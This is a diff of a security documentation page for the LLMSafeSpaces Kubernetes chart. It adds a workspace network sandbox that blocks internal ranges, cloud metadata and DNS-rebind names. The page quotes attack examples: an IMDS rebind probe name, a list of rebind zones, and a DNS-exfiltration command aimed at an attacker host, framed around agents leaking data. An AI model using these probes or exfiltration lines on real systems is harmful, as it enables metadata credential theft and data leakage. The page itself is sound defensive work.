@@ -1166,6 +1166,34 @@
 </li>
       
         <li class="md-nav__item">
+  <a href="#workspace-network-sandbox" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Workspace network sandbox
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Workspace network sandbox">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#example-eks-cilium-eni-mode" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Example (EKS + Cilium ENI mode)
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
   <a href="#egress-allowlisting" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -2721,6 +2749,34 @@
 </li>
       
         <li class="md-nav__item">
+  <a href="#workspace-network-sandbox" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Workspace network sandbox
+      
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="Workspace network sandbox">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#example-eks-cilium-eni-mode" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Example (EKS + Cilium ENI mode)
+      
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
   <a href="#egress-allowlisting" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -3155,34 +3211,139 @@
 </span><span id="__span-7-9"><a id="__codelineno-7-9" name="__codelineno-7-9" href="#__codelineno-7-9"></a><span class="w">    </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">224.0.0.0/4</span><span class="w">       </span><span class="c1"># multicast</span>
 </span></code></pre></div>
 <p>This list mirrors <code>privateOrInternalCIDRs</code> in <a href="https://github.com/lenaxia/LLMSafeSpaces/blob/main/controller/internal/workspace/network_policy.go"><code>controller/internal/workspace/network_policy.go</code></a>. Keep both in sync; the chart test <code>TestG16_DefaultRender_BlockedEgressIncludesAllControllerSideCIDRs</code> pins parity.</p>
-<p><strong>DNS</strong> is explicitly allowed to the kube-dns service:</p>
+<p><strong>DNS</strong> is allowed only to the workspace DNS resolver (see <a href="#workspace-network-sandbox">Workspace network sandbox</a>); the internet rule covers every port except 53 and 853, so a workspace cannot query kube-dns or a public resolver directly. With <code>workspaceDNS.enabled=false</code> the DNS rule targets kube-dns instead:</p>
 <div class="language-yaml highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
 </span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a><span class="w">  </span><span class="nt">dnsNamespace</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">kube-system</span>
 </span><span id="__span-8-3"><a id="__codelineno-8-3" name="__codelineno-8-3" href="#__codelineno-8-3"></a><span class="w">  </span><span class="nt">dnsPodLabelSelector</span><span class="p">:</span>
 </span><span id="__span-8-4"><a id="__codelineno-8-4" name="__codelineno-8-4" href="#__codelineno-8-4"></a><span class="w">    </span><span class="nt">k8s-app</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">kube-dns</span>
 </span></code></pre></div>
-<p>Override on clusters with non-standard DNS.</p>
 <div class="admonition danger">
-<p class="admonition-title">Why the workspaceEgress toggle exists</p>
-<p>Kubernetes NetworkPolicy <strong>unions</strong> allow rules across ALL policies attached to a pod. If both this chart's NP AND a Cilium <code>CiliumNetworkPolicy</code> are in play, effective egress = union = whichever is more permissive. Since this NP allows <code>0.0.0.0/0</code> by default, it defeats FQDN-based allowlists in the CNP. Set <code>networkPolicy.workspaceEgress=false</code> <strong>only</strong> when a CNI-native policy (Cilium CNP, Calico GlobalNetworkPolicy) is enforcing a strict FQDN allowlist — otherwise workspace pods have no egress restriction at all.</p>
+<p class="admonition-title">Disabling the workspace egress NetworkPolicy</p>
+<p>Kubernetes NetworkPolicy <strong>unions</strong> allow rules across all policies attached to a pod, so this NP (internet minus internal ranges) widens a stricter CNP allowlist. Setting <code>networkPolicy.workspaceEgress.enabled=false</code> is still supported, but <strong>the render fails</strong> unless a replacement is in place: either <code>networkPolicy.cilium.enabled=true</code> (the chart then always renders the non-widening internal deny) or the replacement is declared in <code>networkPolicy.workspaceEgress.externalPolicies</code>. The controller refuses to create workspace pods while any declared policy is missing. This closes the 2026-12 incident class: prod disabled this NP in favor of a CNP that had since been deleted, and workspaces ran with no egress policy.</p>
 </div>
+<hr />
+<h2 id="workspace-network-sandbox">Workspace network sandbox<a class="headerlink" href="#workspace-network-sandbox" title="Permanent link">&para;</a></h2>
+<p>Added after the 2026-12 GuardDuty findings (workspace pods looked up <code>169.254.169.254.nip.io</code>, an IMDS DNS-rebind probe). <strong>Workspace internet egress stays unfiltered by design</strong>; the sandbox closes internal ranges only.</p>
+<table>
+<thead>
+<tr>
+<th>Layer</th>
+<th>Where</th>
+<th>What it does</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Egress NetworkPolicy</td>
+<td><code>workspace-network-policy.yaml</code></td>
+<td>Allow-list: DNS to the workspace resolver; the platform endpoints below; <code>0.0.0.0/0</code> and <code>::/0</code> minus every internal range, on every port except 53/853.</td>
+</tr>
+<tr>
+<td>Cilium internal deny</td>
+<td><code>workspace-sandbox-cilium.yaml</code> (<code>networkPolicy.cilium.enabled</code>)</td>
+<td><code>egressDeny</code> rules, which win over <strong>every</strong> allow from any policy: <code>host</code>, <code>remote-node</code>, <code>kube-apiserver</code>, <code>health</code> and <code>unmanaged</code> entities; the internal CIDRs; every pod outside the platform endpoints; DNS to the world. <code>enableDefaultDeny</code> is off, so on its own it never blocks the internet. Rendered even with the NP disabled.</td>
+</tr>
+<tr>
+<td>Workspace DNS resolver</td>
+<td><code>workspace-dns.yaml</code> (<code>workspaceDNS.enabled</code>, default on)</td>
+<td>A dedicated CoreDNS only workspace pods use (the controller sets <code>dnsPolicy: None</code> with its ClusterIP). It answers REFUSED for DNS-rebind names before they leave the cluster.</td>
+</tr>
+<tr>
+<td>Controller gate</td>
+<td><code>--required-sandbox-policies</code></td>
+<td>No workspace pod is created until every sandbox policy and the resolver Service exist in the workspace namespace. A missing one holds the workspace in Creating with a <code>PodBuildFailed</code> condition naming it, re-checked every 30 s.</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Denied ranges</strong>: <code>169.254.0.0/16</code> (IMDS and link-local), <code>fc00::/7</code> (includes the IPv6 IMDS <code>fd00:ec2::254</code>), <code>fe80::/10</code>, RFC1918, CGNAT <code>100.64.0.0/10</code>, loopback, multicast, <code>0.0.0.0/8</code>, and <code>networkPolicy.clusterCIDRs</code> (<code>vpc</code>, <code>node</code>, <code>pod</code>, <code>service</code>, <code>kubeAPIServer</code>). With <code>networkPolicy.profile: production</code> the render fails if any of <code>vpc</code>, <code>node</code>, <code>pod</code> or <code>service</code> is empty.</p>
+<p><strong>Required platform endpoints</strong> (the only in-cluster destinations a workspace reaches):</p>
+<table>
+<thead>
+<tr>
+<th>Endpoint</th>
+<th>Selector, port</th>
+<th>Used for</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Workspace DNS resolver</td>
+<td>release ns, <code>app.kubernetes.io/component=workspace-dns</code>, UDP/TCP 53</td>
+<td>all name resolution</td>
+</tr>
+<tr>
+<td>Platform API (<code>&lt;release&gt;-api</code>)</td>
+<td>release ns, <code>networkPolicy.apiPodLabelSelector</code>, TCP <code>api.service.port</code> (8080)</td>
+<td>pod bootstrap and resync-secrets, the agentd relay WebSocket, board/MCP tools</td>
+</tr>
+<tr>
+<td>Inference relay router</td>
+<td>release ns, <code>app.kubernetes.io/component=relay-router</code>, TCP 8080</td>
+<td>only with <code>controller.inferenceRelay.enabled</code> or <code>allowRelayRouterEgress</code></td>
+</tr>
+<tr>
+<td>llm-relay router</td>
+<td><code>relayOnlyKeyDelivery.namespace</code>, <code>app.kubernetes.io/name=llm-relay-router</code>, TCP 8090</td>
+<td>only with <code>relayOnlyKeyDelivery.enabled</code></td>
+</tr>
+<tr>
+<td>Operator grants (e.g. kubernetes-mcp)</td>
+<td>a separate NetworkPolicy, plus the namespace in <code>networkPolicy.cilium.internalDeny.allowedNamespaces</code></td>
+<td>per-user grants</td>
+</tr>
+</tbody>
+</table>
+<p>Everything public (LLM providers, registries, git hosts, the public API origin <code>api.&lt;domain&gt;</code>) goes over the internet rule. The workspace event bus (<code>controller.workspaceEventbusAddr</code>) has no workspace egress rule today; it is not used in production.</p>
+<p><strong>DNS-rebind refusal.</strong> The resolver refuses, with REFUSED:</p>
+<ul>
+<li>in every zone, names with a private, link-local or CGNAT IPv4 address written in them, dotted or dashed (<code>169.254.169.254.nip.io</code>, <code>x-10-0-0-1.example.com</code>);</li>
+<li>inside the wildcard-IP zones (<code>workspaceDNS.rebindZones</code>: nip.io, sslip.io, xip.io, traefik.me, local.gd, 1u.ms, rbndr.us, rebind.it, rebind.network), also the hex (<code>a9fea9fe.nip.io</code>) and IPv6 (<code>fd00-ec2--254.sslip.io</code>) spellings;</li>
+<li>every name in <code>workspaceDNS.extraBlockedZones</code>.</li>
+</ul>
+<p>Loopback spellings (<code>127.0.0.1.nip.io</code>) still resolve: they reach only the pod itself. Public addresses via nip.io (<code>203-0-113-5.nip.io</code>) keep working.</p>
+<p><em>Why a dedicated CoreDNS and not a Cilium DNS rule</em>: Cilium L7 DNS rules only allow-list names (no deny patterns), an L4 allow on port 53 from any other policy switches the L7 rule off, and <code>toFQDNs</code> is not supported in deny rules. The cluster CoreDNS is not chart-owned and cannot tell workspace pods from other pods (with ENI IPAM they share subnets). A resolver that only workspace pods use is scoped by construction.</p>
+<p><strong>Residual risk</strong></p>
+<ul>
+<li>A name with no address in it whose record points at an internal address (attacker-controlled <code>rebind.attacker.com A 169.254.169.254</code>) still resolves: CoreDNS cannot filter answers. The connection is then dropped by the egress deny, which is the primary control. The lookup may still reach the VPC resolver and show up in GuardDuty.</li>
+<li>DNS over HTTPS on 443 bypasses the resolver (it is internet traffic); the answers are still subject to the egress deny.</li>
+<li>The EKS <strong>public</strong> API endpoint is an internet address and stays reachable. Workspace pods carry no Kubernetes API credential (no service-account token automount). Restrict it with the cluster's <code>publicAccessCidrs</code>.</li>
+<li>ICMP to the internet is not allowed by the NetworkPolicy (its internet rule lists TCP/UDP port ranges so it can skip 53/853).</li>
+<li><code>legacyClusterDNSEgress: true</code> (the rollout lever for pods created before the resolver) lets a workspace query kube-dns directly and skip the rebind refusal. Turn it off once the workspaces have been recycled.</li>
+<li>Without Cilium, the NetworkPolicy alone is the control: a widening allow policy from elsewhere is unioned with it.</li>
+</ul>
+<h3 id="example-eks-cilium-eni-mode">Example (EKS + Cilium ENI mode)<a class="headerlink" href="#example-eks-cilium-eni-mode" title="Permanent link">&para;</a></h3>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
+</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a><span class="w">  </span><span class="nt">profile</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">production</span>
+</span><span id="__span-9-3"><a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a><span class="w">  </span><span class="nt">clusterCIDRs</span><span class="p">:</span>
+</span><span id="__span-9-4"><a id="__codelineno-9-4" name="__codelineno-9-4" href="#__codelineno-9-4"></a><span class="w">    </span><span class="nt">vpc</span><span class="p">:</span><span class="w"> </span><span class="p p-Indicator">[</span><span class="s">"10.42.0.0/16"</span><span class="p p-Indicator">]</span>
+</span><span id="__span-9-5"><a id="__codelineno-9-5" name="__codelineno-9-5" href="#__codelineno-9-5"></a><span class="w">    </span><span class="nt">node</span><span class="p">:</span><span class="w"> </span><span class="p p-Indicator">[</span><span class="s">"10.42.0.0/16"</span><span class="p p-Indicator">]</span>
+</span><span id="__span-9-6"><a id="__codelineno-9-6" name="__codelineno-9-6" href="#__codelineno-9-6"></a><span class="w">    </span><span class="nt">pod</span><span class="p">:</span><span class="w"> </span><span class="p p-Indicator">[</span><span class="s">"10.42.0.0/16"</span><span class="p p-Indicator">]</span><span class="w">      </span><span class="c1"># ENI IPAM: pod IPs are VPC IPs</span>
+</span><span id="__span-9-7"><a id="__codelineno-9-7" name="__codelineno-9-7" href="#__codelineno-9-7"></a><span class="w">    </span><span class="nt">service</span><span class="p">:</span><span class="w"> </span><span class="p p-Indicator">[</span><span class="s">"172.20.0.0/16"</span><span class="p p-Indicator">]</span>
+</span><span id="__span-9-8"><a id="__codelineno-9-8" name="__codelineno-9-8" href="#__codelineno-9-8"></a><span class="w">  </span><span class="nt">cilium</span><span class="p">:</span>
+</span><span id="__span-9-9"><a id="__codelineno-9-9" name="__codelineno-9-9" href="#__codelineno-9-9"></a><span class="w">    </span><span class="nt">enabled</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span>
+</span><span id="__span-9-10"><a id="__codelineno-9-10" name="__codelineno-9-10" href="#__codelineno-9-10"></a><span class="w">    </span><span class="nt">internalDeny</span><span class="p">:</span>
+</span><span id="__span-9-11"><a id="__codelineno-9-11" name="__codelineno-9-11" href="#__codelineno-9-11"></a><span class="w">      </span><span class="nt">allowedNamespaces</span><span class="p">:</span><span class="w"> </span><span class="p p-Indicator">[</span><span class="nv">kubernetes-mcp</span><span class="p p-Indicator">]</span>
+</span><span id="__span-9-12"><a id="__codelineno-9-12" name="__codelineno-9-12" href="#__codelineno-9-12"></a><span class="nt">workspaceDNS</span><span class="p">:</span>
+</span><span id="__span-9-13"><a id="__codelineno-9-13" name="__codelineno-9-13" href="#__codelineno-9-13"></a><span class="w">  </span><span class="nt">legacyClusterDNSEgress</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span><span class="w">   </span><span class="c1"># first release only, then remove</span>
+</span></code></pre></div>
+<p>The e2e <code>scripts/workspace-egress-sandbox-e2e.sh</code> (workflow <code>workspace-egress-sandbox-e2e.yml</code>) runs this on kind with Cilium and fails if a workspace pod reaches any internal target.</p>
 <hr />
 <h2 id="egress-allowlisting">Egress allowlisting<a class="headerlink" href="#egress-allowlisting" title="Permanent link">&para;</a></h2>
 <p>The default <code>allowedEgressCIDRs: ["0.0.0.0/0"]</code> with RFC1918/CGNAT/metadata blocking is the "allow public internet, block internal" baseline (the <code>public</code> posture). For tighter deployments, switch to the destination-allowlist posture (<strong>#821</strong>) instead of narrowing <code>allowedEgressCIDRs</code>:</p>
 <h3 id="destination-allowlist-mode-821">Destination allowlist mode (#821)<a class="headerlink" href="#destination-allowlist-mode-821" title="Permanent link">&para;</a></h3>
-<div class="language-yaml highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
-</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a><span class="w">  </span><span class="nt">workspaceEgress</span><span class="p">:</span>
-</span><span id="__span-9-3"><a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a><span class="w">    </span><span class="nt">mode</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">allowlist</span><span class="w">          </span><span class="c1"># public (default) | allowlist</span>
-</span><span id="__span-9-4"><a id="__codelineno-9-4" name="__codelineno-9-4" href="#__codelineno-9-4"></a><span class="w">    </span><span class="nt">allowlist</span><span class="p">:</span>
-</span><span id="__span-9-5"><a id="__codelineno-9-5" name="__codelineno-9-5" href="#__codelineno-9-5"></a><span class="w">      </span><span class="c1"># Data-plane: LLM inference endpoints (direct-to-Zen, provider APIs)</span>
-</span><span id="__span-9-6"><a id="__codelineno-9-6" name="__codelineno-9-6" href="#__codelineno-9-6"></a><span class="w">      </span><span class="nt">llmCIDRs</span><span class="p">:</span>
-</span><span id="__span-9-7"><a id="__codelineno-9-7" name="__codelineno-9-7" href="#__codelineno-9-7"></a><span class="w">        </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">203.0.113.0/24</span><span class="w">     </span><span class="c1"># example — resolve your real endpoints</span>
-</span><span id="__span-9-8"><a id="__codelineno-9-8" name="__codelineno-9-8" href="#__codelineno-9-8"></a><span class="w">      </span><span class="c1"># Tooling: package registries + git hosts (the #821 data-plane/tooling</span>
-</span><span id="__span-9-9"><a id="__codelineno-9-9" name="__codelineno-9-9" href="#__codelineno-9-9"></a><span class="w">      </span><span class="c1"># split; enabled=false yields an LLM/relay-only posture)</span>
-</span><span id="__span-9-10"><a id="__codelineno-9-10" name="__codelineno-9-10" href="#__codelineno-9-10"></a><span class="w">      </span><span class="nt">tooling</span><span class="p">:</span>
-</span><span id="__span-9-11"><a id="__codelineno-9-11" name="__codelineno-9-11" href="#__codelineno-9-11"></a><span class="w">        </span><span class="nt">enabled</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span>
-</span><span id="__span-9-12"><a id="__codelineno-9-12" name="__codelineno-9-12" href="#__codelineno-9-12"></a><span class="w">        </span><span class="nt">cidrs</span><span class="p">:</span>
-</span><span id="__span-9-13"><a id="__codelineno-9-13" name="__codelineno-9-13" href="#__codelineno-9-13"></a><span class="w">          </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">198.51.100.0/24</span><span class="w">  </span><span class="c1"># example</span>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="w">  </span><span class="nt">workspaceEgress</span><span class="p">:</span>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="w">    </span><span class="nt">mode</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">allowlist</span><span class="w">          </span><span class="c1"># public (default) | allowlist</span>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="w">    </span><span class="nt">allowlist</span><span class="p">:</span>
+</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="w">      </span><span class="c1"># Data-plane: LLM inference endpoints (direct-to-Zen, provider APIs)</span>
+</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="w">      </span><span class="nt">llmCIDRs</span><span class="p">:</span>
+</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="w">        </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">203.0.113.0/24</span><span class="w">     </span><span class="c1"># example — resolve your real endpoints</span>
+</span><span id="__span-10-8"><a id="__codelineno-10-8" name="__codelineno-10-8" href="#__codelineno-10-8"></a><span class="w">      </span><span class="c1"># Tooling: package registries + git hosts (the #821 data-plane/tooling</span>
+</span><span id="__span-10-9"><a id="__codelineno-10-9" name="__codelineno-10-9" href="#__codelineno-10-9"></a><span class="w">      </span><span class="c1"># split; enabled=false yields an LLM/relay-only posture)</span>
+</span><span id="__span-10-10"><a id="__codelineno-10-10" name="__codelineno-10-10" href="#__codelineno-10-10"></a><span class="w">      </span><span class="nt">tooling</span><span class="p">:</span>
+</span><span id="__span-10-11"><a id="__codelineno-10-11" name="__codelineno-10-11" href="#__codelineno-10-11"></a><span class="w">        </span><span class="nt">enabled</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span>
+</span><span id="__span-10-12"><a id="__codelineno-10-12" name="__codelineno-10-12" href="#__codelineno-10-12"></a><span class="w">        </span><span class="nt">cidrs</span><span class="p">:</span>
+</span><span id="__span-10-13"><a id="__codelineno-10-13" name="__codelineno-10-13" href="#__codelineno-10-13"></a><span class="w">          </span><span class="p p-Indicator">-</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">198.51.100.0/24</span><span class="w">  </span><span class="c1"># example</span>
 </span></code></pre></div>
 <p>In <code>allowlist</code> mode the general public-internet rule is <strong>not rendered</strong>. Egress is limited to:</p>
 <table>
@@ -3241,23 +3402,23 @@
 <hr />
 <h2 id="datastore-networkpolicies">Datastore NetworkPolicies<a class="headerlink" href="#datastore-networkpolicies" title="Permanent link">&para;</a></h2>
 <p>The chart ships NetworkPolicies blocking ingress to Postgres and Valkey except from the API deployment and the migration Job. Workspace pods (selectable by <code>component=workspace</code>) <strong>cannot</strong> reach the datastores directly. This is gated by <code>networkPolicy.enabled</code> and <code>datastore.networkPolicy.enabled</code>.</p>
-<div class="language-yaml highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="nt">datastore</span><span class="p">:</span>
-</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="w">  </span><span class="nt">networkPolicy</span><span class="p">:</span>
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="w">    </span><span class="nt">enabled</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span>
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="w">    </span><span class="nt">postgresPodSelectorLabels</span><span class="p">:</span>
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="w">      </span><span class="nt">app</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">postgres</span><span class="w">       </span><span class="c1"># match your Postgres pods</span>
-</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="w">    </span><span class="nt">valkeyPodSelectorLabels</span><span class="p">:</span>
-</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="w">      </span><span class="nt">app</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">valkey</span><span class="w">         </span><span class="c1"># match your Valkey/Redis pods</span>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a><span class="nt">datastore</span><span class="p">:</span>
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a><span class="w">  </span><span class="nt">networkPolicy</span><span class="p">:</span>
+</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a><span class="w">    </span><span class="nt">enabled</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">true</span>
+</span><span id="__span-11-4"><a id="__codelineno-11-4" name="__codelineno-11-4" href="#__codelineno-11-4"></a><span class="w">    </span><span class="nt">postgresPodSelectorLabels</span><span class="p">:</span>
+</span><span id="__span-11-5"><a id="__codelineno-11-5" name="__codelineno-11-5" href="#__codelineno-11-5"></a><span class="w">      </span><span class="nt">app</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">postgres</span><span class="w">       </span><span class="c1"># match your Postgres pods</span>
+</span><span id="__span-11-6"><a id="__codelineno-11-6" name="__codelineno-11-6" href="#__codelineno-11-6"></a><span class="w">    </span><span class="nt">valkeyPodSelectorLabels</span><span class="p">:</span>
+</span><span id="__span-11-7"><a id="__codelineno-11-7" name="__codelineno-11-7" href="#__codelineno-11-7"></a><span class="w">      </span><span class="nt">app</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">valkey</span><span class="w">         </span><span class="c1"># match your Valkey/Redis pods</span>
 </span></code></pre></div>
 <p>The defaults match <code>local/postgres-redis.yaml</code>. If you deploy Postgres via the Bitnami chart, override with <code>{ app.kubernetes.io/name: postgresql }</code>.</p>
 <hr />
 <h2 id="api-ingress-restriction">API ingress restriction<a class="headerlink" href="#api-ingress-restriction" title="Permanent link">&para;</a></h2>
 <p>By default the API pod admits traffic from any source (the ingress controller + any in-cluster pod). There is an opt-in default-deny ingress policy for the API itself:</p>
-<div class="language-yaml highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
-</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a><span class="w">  </span><span class="nt">apiIngressRestricted</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">false</span><span class="w">   </span><span class="c1"># opt-in</span>
-</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a><span class="w">  </span><span class="nt">apiIngressSourcePodSelector</span><span class="p">:</span><span class="w">  </span><span class="c1"># allowed user-traffic source</span>
-</span><span id="__span-11-4"><a id="__codelineno-11-4" name="__codelineno-11-4" href="#__codelineno-11-4"></a><span class="w">    </span><span class="nt">app.kubernetes.io/name</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">llmsafespaces</span>
-</span><span id="__span-11-5"><a id="__codelineno-11-5" name="__codelineno-11-5" href="#__codelineno-11-5"></a><span class="w">    </span><span class="nt">app.kubernetes.io/component</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">frontend</span>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
+</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a><span class="w">  </span><span class="nt">apiIngressRestricted</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">false</span><span class="w">   </span><span class="c1"># opt-in</span>
+</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a><span class="w">  </span><span class="nt">apiIngressSourcePodSelector</span><span class="p">:</span><span class="w">  </span><span class="c1"># allowed user-traffic source</span>
+</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a><span class="w">    </span><span class="nt">app.kubernetes.io/name</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">llmsafespaces</span>
+</span><span id="__span-12-5"><a id="__codelineno-12-5" name="__codelineno-12-5" href="#__codelineno-12-5"></a><span class="w">    </span><span class="nt">app.kubernetes.io/component</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">frontend</span>
 </span></code></pre></div>
 <p>When <code>true</code>, the policy admits only:</p>
 <ul>
@@ -3269,16 +3430,15 @@
 <hr />
 <h2 id="ipv6-caveats">IPv6 caveats<a class="headerlink" href="#ipv6-caveats" title="Permanent link">&para;</a></h2>
 <div class="admonition info">
-<p class="admonition-title">IPv6 egress is denied by default (G43 resolved)</p>
-<p>The workspace egress NetworkPolicy has <code>policyTypes: [Egress]</code>, which default-denies ALL egress not explicitly allowed. The <code>allowedEgressCIDRs: [0.0.0.0/0]</code> matches IPv4 only (Kubernetes <code>ipBlock</code> CIDRs are address-family-specific). IPv6 traffic is denied by omission — no egress rule matches <code>::/0</code>.</p>
-<p><strong>If you need IPv6 egress</strong> (e.g. your LLM provider is IPv6-only), add <code>::/0</code> (with appropriate exceptions for ULA/link-local) to <code>networkPolicy.allowedEgressCIDRs</code> in your Helm values. Without that, workspace pods are effectively IPv4-only for external connectivity.</p>
+<p class="admonition-title">IPv6 egress</p>
+<p>The <code>public</code> posture renders <code>::/0</code> next to <code>0.0.0.0/0</code>, minus <code>networkPolicy.blockedEgressCIDRsV6</code> (ULA <code>fc00::/7</code> — which includes the IPv6 IMDS <code>fd00:ec2::254</code> — link-local, loopback, multicast) and the IPv6 entries of <code>networkPolicy.clusterCIDRs</code>. On IPv4-only clusters this has no effect.</p>
 </div>
 <hr />
 <h2 id="dns-exfiltration">DNS exfiltration<a class="headerlink" href="#dns-exfiltration" title="Permanent link">&para;</a></h2>
-<p>DNS is allowed to kube-dns on port 53 (UDP/TCP). This is required for the workspace to resolve any external host on boot. The threat: an agent can encode exfiltrated data in DNS query names (e.g. <code>curl secret.attacker.com</code> or a DNS-tunneling client).</p>
+<p>DNS is allowed to the workspace DNS resolver on port 53 (UDP/TCP). This is required for the workspace to resolve any external host on boot. The threat: an agent can encode exfiltrated data in DNS query names (e.g. <code>curl secret.attacker.com</code> or a DNS-tunneling client).</p>
 <h3 id="current-state">Current state<a class="headerlink" href="#current-state" title="Permanent link">&para;</a></h3>
 <ul>
-<li>The chart's egress NP allows port 53 to kube-dns <strong>and</strong> <code>0.0.0.0/0</code> (minus RFC1918) — so external DNS resolvers (e.g. <code>8.8.8.8:53</code>) are also reachable (gap G30, accepted — standard NetworkPolicy cannot restrict DNS by domain). The two rules are OR-ed.</li>
